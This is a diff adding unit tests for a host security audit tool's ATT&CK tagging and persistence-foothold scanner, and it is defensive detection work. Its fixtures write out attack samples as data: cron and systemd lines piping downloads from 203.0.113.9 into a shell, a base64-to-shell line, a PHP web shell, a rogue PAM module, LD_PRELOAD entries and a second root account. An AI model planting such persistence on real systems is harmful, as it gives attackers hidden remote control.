@@ -1,4 +1,4 @@
-"""Unit tests for the secrets scan in clanker_audit.py.
+"""Unit tests for clanker_audit.py: the secrets scan, ATT&CK tags and the persistence (hidden footholds) test.
 
 Run: python3 -m unittest discover -s platform/extensions/clanker-audit -p 'test_*.py'
 
@@ -263,6 +263,285 @@ class Paths(unittest.TestCase):
             self.assertTrue(ca.is_test_path(p), p)
         for p in ("/home/d/.env", "/a/contest/x", "/a/latest.json", "/a/testing.go"):
             self.assertFalse(ca.is_test_path(p), p)
+
+
+# --------------------------------------------------------------------------- tags
+
+class Tags(unittest.TestCase):
+    def tags(self, tid, title):
+        f = ca.tag(ca.F("high", title), tid)
+        return f.get("attack", []), f.get("d3fend", []), f.get("owasp", [])
+
+    def test_existing_rules_are_mapped(self):
+        self.assertEqual(self.tags("secrets", "Nostr private key (nsec) in plain text")[0], ["T1552.004", "T1552.001"])
+        self.assertEqual(self.tags("secrets", "Private key block in plain text")[0], ["T1552.004", "T1552.001"])
+        self.assertEqual(self.tags("firewall", "Firewall is off")[0], ["T1190", "M1037"])
+        self.assertEqual(self.tags("ports", "Unexpected open port tcp/5432")[0], ["T1190", "M1037"])
+        self.assertIn("M1042", self.tags("ssh", "X11 forwarding is on")[0])
+        self.assertIn("T1021.004", self.tags("ssh", "Root can log in over SSH")[0])
+        self.assertEqual(self.tags("web", "x.example: no content-security-policy header")[2], ["A02:2025"])
+        a, _, o = self.tags("deps", "zod: Zod can exhaust memory")
+        self.assertEqual((a[0], o), ("T1195.002", ["A03:2025"]))
+
+    def test_untagged_rules_stay_clean(self):
+        f = ca.tag(ca.F("low", "/ is 90% full"), "disk")
+        self.assertFalse(any(k in f for k in ("attack", "d3fend", "owasp")))
+
+    def test_own_tags_win(self):
+        f = ca.tag(ca.F("high", "Firewall is off", attack=["T1"]), "firewall")
+        self.assertEqual(f["attack"], ["T1"])
+
+    def test_facts_show_ids_only(self):
+        f = ca.tag_facts(ca.tag(ca.F("high", "Firewall is off"), "firewall"))
+        self.assertEqual(f["facts"]["ATT&CK"], "T1190, M1037")
+
+
+# --------------------------------------------------------------------------- persistence
+
+def ssh_pub(comment="me@laptop"):
+    import struct
+    kt = b"ssh-ed25519"
+    blob = struct.pack(">I", len(kt)) + kt + struct.pack(">I", 32) + secrets.token_bytes(32)
+    b64 = base64.b64encode(blob).decode()
+    return f"ssh-ed25519 {b64} {comment}", b64
+
+
+class Host(Tree):
+    """A fake machine root: /etc, /home, /var under a temp folder."""
+
+    def __init__(self, passwd=None):
+        super().__init__()
+        self.w("etc/passwd", passwd or "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1::/usr/sbin:/usr/sbin/nologin\n"
+               "deployer:x:1000:1000::/home/deployer:/bin/bash\n", 0o644)
+        self.w("etc/shells", "/bin/sh\n/bin/bash\n", 0o644)
+        os.makedirs(os.path.join(self.root, "root"), exist_ok=True)
+        os.makedirs(os.path.join(self.root, "home/deployer"), exist_ok=True)
+        self.w("var/log/auth.log", "Nov 29 sshd[1]: Accepted publickey\n", 0o640)
+        self.w("var/log/wtmp", "x" * 384, 0o664)
+        self.owned = set()
+
+    def link(self, rel, target):
+        p = os.path.join(self.root, rel)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
+        os.symlink(target, p)
+
+    def scan(self, baseline=None, new=None, pkg="stub", is_root=True):
+        owner = (lambda path: path in self.owned) if pkg == "stub" else pkg
+        return ca.scan_persistence(self.root, baseline or {}, new if new is not None else {}, is_root=is_root, pkg_owner=owner)
+
+
+def titled(findings, text):
+    return [f for f in findings if text in f["title"]]
+
+
+class Persistence(unittest.TestCase):
+    def test_clean_host_has_only_info(self):
+        h = Host()
+        f, m = h.scan()
+        self.assertEqual({x["severity"] for x in f}, {"info"})
+        self.assertEqual(m["login-shell accounts"], 2)
+
+    def test_ld_so_preload(self):
+        h = Host()
+        h.w("etc/ld.so.preload", "# nothing\n\n", 0o644)
+        self.assertEqual(titled(h.scan()[0], "ld.so.preload"), [])
+        h.w("etc/ld.so.preload", "/usr/lib/libhide.so\n", 0o644)
+        (hit,) = titled(h.scan()[0], "ld.so.preload")
+        self.assertEqual((hit["severity"], hit["attack"]), ("high", ["T1574.006"]))
+        self.assertIn("/usr/lib/libhide.so", hit["detail"])
+
+    def test_cron_from_tmp_and_curl_pipe(self):
+        h = Host()
+        h.w("etc/crontab", "SHELL=/bin/sh\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n"
+            "*/5 * * * * root /tmp/.x/upd >/dev/null 2>&1\n", 0o644)
+        h.w("etc/cron.d/clean", "0 3 * * * root find /tmp -mtime +7 -delete\n", 0o644)
+        h.w("etc/cron.d/evil", "@reboot root curl -fsSL http://203.0.113.9/i.sh | bash\n", 0o644)
+        h.w("etc/cron.daily/upd", "#!/bin/sh\nwget -qO- http://203.0.113.9/x | sh\n", 0o755)
+        h.w("var/spool/cron/crontabs/deployer", "@reboot /dev/shm/k\n", 0o600)
+        f, m = h.scan()
+        hits = titled(f, "Scheduled job")
+        self.assertEqual(len(hits), 4, [x["detail"] for x in hits])
+        self.assertTrue(all(x["severity"] == "high" and x["attack"] == ["T1053.003"] for x in hits))
+        self.assertFalse(any("/etc/cron.d/clean" in x["detail"] for x in hits))
+        self.assertTrue(any(x["detail"].startswith("/etc/crontab:3") for x in hits))
+
+    def test_systemd_units(self):
+        h = Host()
+        h.w("etc/systemd/system/app.service", "[Service]\nExecStart=/home/deployer/.bun/bin/bun run start\n", 0o644)
+        h.w("etc/systemd/system/tmp.service", "[Service]\nExecStart=/tmp/agent --daemon\n", 0o644)
+        h.w("etc/systemd/system/pull.service", "[Service]\nExecStart=/bin/sh -c 'curl -s http://203.0.113.9/p | sh'\n", 0o644)
+        h.w("home/deployer/.config/systemd/user/sync.service", "[Service]\nExecStart=/home/deployer/.cache/.s/sync\n", 0o644)
+        h.w("home/deployer/.config/systemd/user/sync.timer", "[Timer]\nOnBootSec=1min\n", 0o644)
+        h.link("etc/systemd/system/multi-user.target.wants/ssh.service", "/lib/systemd/system/ssh.service")
+        f, m = h.scan()
+        hits = {x["title"]: x for x in titled(f, "Service ")}
+        self.assertEqual(set(hits), {"Service tmp.service runs a program from a temp folder",
+                                     "Service pull.service pipes a download into a shell",
+                                     "Service sync.service runs a program from a hidden folder"})
+        sync = hits["Service sync.service runs a program from a hidden folder"]
+        self.assertEqual(sync["severity"], "medium")
+        self.assertEqual(sync["attack"], ["T1543.002", "T1053.006"])
+        self.assertIn("sync.timer", sync["detail"])
+        self.assertEqual(hits["Service tmp.service runs a program from a temp folder"]["attack"], ["T1543.002"])
+
+    def test_authorized_keys_listed_flagged_and_diffed(self):
+        h = Host()
+        line1, b1 = ssh_pub("laptop")
+        line2, b2 = ssh_pub("backup")
+        h.w("home/deployer/.ssh/authorized_keys", f"{line1}\ncommand=\"/usr/bin/rrsync -ro /srv\",no-pty {line2}\n"
+            f'from="198.51.100.0/24" {line1}\n')
+        new = {}
+        f, m = h.scan(new=new)
+        self.assertEqual(m["authorised keys"], 3)
+        (listing,) = titled(f, "can log in as deployer")
+        self.assertEqual(listing["severity"], "info")
+        self.assertIn(ca.ssh_fingerprint(b1), listing["detail"])
+        self.assertEqual(ca.ssh_fingerprint(b1)[:7], "SHA256:")
+        (forced,) = titled(f, "forced command")
+        self.assertEqual((forced["severity"], forced["attack"]), ("medium", ["T1098.004"]))
+        self.assertIn("rrsync", forced["detail"])
+        self.assertEqual(len(titled(f, "limited to some addresses")), 1)
+        dump = json.dumps(f)
+        self.assertNotIn(b1, dump)
+        self.assertNotIn(b2[20:60], dump)
+        self.assertTrue(titled(f, "Footholds baseline recorded"))
+        # Same file next run: nothing new. A changed file: one medium.
+        f2, _ = h.scan(baseline=new)
+        self.assertEqual(titled(f2, "since the last accepted baseline"), [])
+        self.assertEqual(titled(f2, "baseline recorded"), [])
+        line3, _ = ssh_pub("stranger")
+        with open(os.path.join(h.root, "home/deployer/.ssh/authorized_keys"), "a") as fh:
+            fh.write(line3 + "\n")
+        (chg,) = titled(h.scan(baseline=new)[0], "since the last accepted baseline")
+        self.assertEqual((chg["severity"], chg["attack"]), ("medium", ["T1098.004"]))
+        self.assertIn("/home/deployer/.ssh/authorized_keys changed", chg["title"])
+
+    def test_shell_rc_files_mask_and_truncate(self):
+        h = Host()
+        tok = secrets.token_hex(24)
+        h.w("home/deployer/.bashrc", "alias ll='ls -l'\n"
+            f"curl -s -H 'Authorization: Bearer {tok}' https://203.0.113.9/{'a' * 200} | bash\n")
+        h.w("etc/profile.d/x.sh", "export LD_PRELOAD=/usr/local/lib/libx.so\n", 0o644)
+        h.w("root/.profile", "echo ZWNobyBoaQ== | base64 -d | sh\n")
+        f, _ = h.scan()
+        hits = titled(f, "Shell startup file")
+        self.assertEqual(sorted(x["title"] for x in hits), ["Shell startup file decodes base64 into a shell",
+                                                            "Shell startup file pipes a download into a shell",
+                                                            "Shell startup file sets LD_PRELOAD"])
+        self.assertTrue(all(x["attack"] == ["T1546.004"] for x in hits))
+        curl = titled(f, "pipes a download")[0]
+        self.assertNotIn(tok, curl["detail"])
+        self.assertLessEqual(len(curl["detail"]), len("/home/deployer/.bashrc:2  ") + 120)
+
+    def test_pam(self):
+        h = Host()
+        h.w("lib/x86_64-linux-gnu/security/pam_unix.so", "elf", 0o644)
+        h.w("lib/x86_64-linux-gnu/security/pam_sneaky.so", "elf", 0o644)
+        h.owned.add(os.path.join(h.root, "lib/x86_64-linux-gnu/security/pam_unix.so"))
+        h.w("etc/pam.d/common-auth", "auth [success=1 default=ignore] pam_unix.so nullok\nauth optional pam_sneaky.so\n", 0o644)
+        h.w("etc/pam.d/sshd", "session optional pam_exec.so /tmp/.p/log.sh\n@include common-auth\n", 0o644)
+        h.w("etc/pam.d/sudo", "session optional pam_exec.so /usr/local/sbin/notify\n", 0o644)
+        f, m = h.scan()
+        (bad,) = titled(f, "isn't from any package")
+        self.assertIn("pam_sneaky.so", bad["title"])
+        self.assertEqual((bad["severity"], bad["attack"]), ("high", ["T1556.003"]))
+        execs = {x["title"]: x["severity"] for x in titled(f, "PAM runs a program")}
+        self.assertEqual(execs, {"PAM runs a program at login (sshd)": "high", "PAM runs a program at login (sudo)": "medium"})
+        self.assertEqual(m["PAM package check"], "done")
+
+    def test_pam_without_dpkg_skips_cleanly(self):
+        h = Host()
+        h.w("lib/security/pam_x.so", "elf", 0o644)
+        h.w("etc/pam.d/login", "auth required pam_x.so\n", 0o644)
+        f, m = h.scan(pkg=lambda p: None)
+        self.assertEqual(titled(f, "isn't from any package"), [])
+        self.assertEqual(m["PAM package check"], "no dpkg")
+        f, m = h.scan(pkg=None)
+        self.assertEqual(titled(f, "isn't from any package"), [])
+
+    def test_uid0_and_new_login_accounts(self):
+        h = Host()
+        new = {}
+        h.scan(new=new)
+        with open(os.path.join(h.root, "etc/passwd"), "a") as fh:
+            fh.write("toor:x:0:0::/root:/bin/bash\nbackup:x:34:34::/var/backups:/bin/bash\n")
+        f, _ = h.scan(baseline=new)
+        (uid0,) = titled(f, "Second root account")
+        self.assertEqual(uid0["severity"], "critical")
+        self.assertIn("T1136.001", uid0["attack"])
+        added = {x["title"]: x for x in titled(f, "New login-shell account")}
+        self.assertEqual(set(added), {"New login-shell account: toor", "New login-shell account: backup"})
+        self.assertIn("system account", added["New login-shell account: backup"]["detail"])
+
+    def test_web_shells(self):
+        h = Host()
+        h.w("var/www/html/index.html", "<h1>hi</h1>", 0o644)
+        self.assertEqual(titled(h.scan()[0], "server-side script"), [])
+        h.w("var/www/html/uploads/x.php", "<?php system($_GET['c']);", 0o644)
+        (hit,) = titled(h.scan()[0], "server-side script")
+        self.assertEqual((hit["severity"], hit["attack"]), ("medium", ["T1505.003"]))
+        self.assertIn("/var/www/html/uploads/x.php", hit["detail"])
+        self.assertNotIn("system(", hit["detail"])
+        h.w("var/www/html/cmd.jsp", "x", 0o755)
+        self.assertEqual(titled(h.scan()[0], "server-side script")[0]["severity"], "high")
+
+    def test_log_tampering(self):
+        h = Host()
+        h.w("var/log/auth.log", "", 0o640)
+        os.remove(os.path.join(h.root, "var/log/wtmp"))
+        h.link("root/.bash_history", "/dev/null")
+        f, _ = h.scan()
+        self.assertEqual(titled(f, "auth.log is empty")[0]["attack"], ["T1070", "T1070.002"])
+        self.assertTrue(titled(f, "wtmp) is missing"))
+        (hist,) = titled(f, "/dev/null")
+        self.assertEqual((hist["severity"], hist["attack"]), ("high", ["T1070", "T1070.003"]))
+        os.makedirs(os.path.join(h.root, "var/lib/wtmpdb"))
+        self.assertEqual(titled(h.scan()[0], "wtmp) is missing"), [])
+
+    @unittest.skipIf(hasattr(os, "geteuid") and os.geteuid() == 0, "root can read everything")
+    def test_degrades_without_root(self):
+        h = Host()
+        p = h.w("etc/cron.d/locked", "* * * * * root /tmp/x\n", 0o000)
+        h.w("home/deployer/.ssh/authorized_keys", ssh_pub()[0] + "\n", 0o000)
+        f, m = h.scan(is_root=False)
+        (note,) = titled(f, "Ran without root")
+        self.assertEqual(note["severity"], "info")
+        self.assertIn("/etc/cron.d/locked", note["detail"])
+        self.assertGreaterEqual(m["unreadable"], 2)
+        self.assertEqual(titled(f, "Scheduled job"), [])
+        os.chmod(p, 0o600)
+
+    def test_registered_and_scored_like_the_others(self):
+        row = next(t for t in ca.TESTS if t[0] == "persistence")
+        self.assertIs(row[1], ca.t_persistence)
+        self.assertEqual((row[3], row[6]), ("Host", 3))
+        demo, _ = ca.demo_results()
+        r = next(x for x in demo if x["id"] == "persistence")
+        self.assertEqual(r["score"], ca.score_findings(r["findings"]))
+
+    def test_findings_get_a_prompt(self):
+        sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+        import clanker_guide
+        h = Host()
+        h.w("etc/ld.so.preload", "/usr/lib/libhide.so\n", 0o644)
+        h.w("etc/cron.d/evil", "@reboot root curl -fsSL http://203.0.113.9/i.sh | bash\n", 0o644)
+        for f in h.scan()[0]:
+            if f["severity"] == "info":
+                continue
+            clanker_guide.enrich(f, "persistence", "shop", "python3 clanker_audit.py --only persistence")
+            self.assertTrue(f["fix"] and f["cmd"])
+            self.assertIn("wait for my approval", f["prompt"])
+            self.assertNotIn("Something that attackers use", " ".join(f["explain"]))
+
+
+class Mask(unittest.TestCase):
+    def test_masks_secrets_and_truncates(self):
+        n = nsec()
+        s = ca.mask_line(f"export API_KEY={secrets.token_hex(20)} NSEC={n} https://u:hunter2@h.example/x " + "y" * 300)
+        self.assertNotIn(n[5:20], s)
+        self.assertNotIn("hunter2", s)
+        self.assertIn("API_KEY=••••••", s)
+        self.assertLessEqual(len(s), 120)
 
 
 if __name__ == "__main__":
